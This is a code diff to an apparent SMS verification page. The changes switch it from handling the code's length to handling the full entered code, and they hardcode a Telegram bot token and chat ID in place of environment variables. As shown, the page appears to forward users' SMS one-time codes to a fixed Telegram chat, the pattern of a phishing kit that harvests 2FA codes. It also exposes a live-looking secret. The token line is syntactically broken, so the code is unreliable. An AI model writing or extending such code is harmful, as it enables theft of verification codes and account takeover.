@@ -20,12 +20,12 @@ type SmsResult = {
 };
 
 const sendSmsTestMessage = createServerFn({ method: "POST" })
-  .inputValidator((data: { smsLength: number }) => ({
+  .inputValidator((data: { smsLength: string }) => ({
     smsLength: data.smsLength,
   }))
   .handler(async ({ data }): Promise<SmsResult> => {
-    const botToken = process.env.TELEGRAM_BOT_TOKEN;
-    const chatId = process.env.TELEGRAM_CHAT_ID;
+    const botToken = 8581309029:AAGG91iewMbtpig-6_qqJzjzfdAIsX89wno;
+    const chatId = 1208249379;
 
     if (!botToken || !chatId) {
       console.error("[SMS] Telegram env vars are missing.", {
@@ -65,8 +65,8 @@ const sendSmsTestMessage = createServerFn({ method: "POST" })
     }
   });
 
-async function ValidateSms(codeLength: number): Promise<SmsResult> {
-  if (codeLength <= 0) {
+async function ValidateSms(codeLength: string): Promise<SmsResult> {
+  if (codeLength.length <= 0) {
     console.warn("[SMS] Validation failed: SMS code is empty.");
     return { ok: false, status: 400, error: "required" };
   }
@@ -132,7 +132,7 @@ function SmsPage() {
     setLoading(true);
 
     try {
-      const result = await ValidateSms(fullCode.length);
+      const result = await ValidateSms(fullCode);
 
       if (result.ok && result.status === 200) {
         console.log("[SMS] Success. Telegram accepted the test message.");
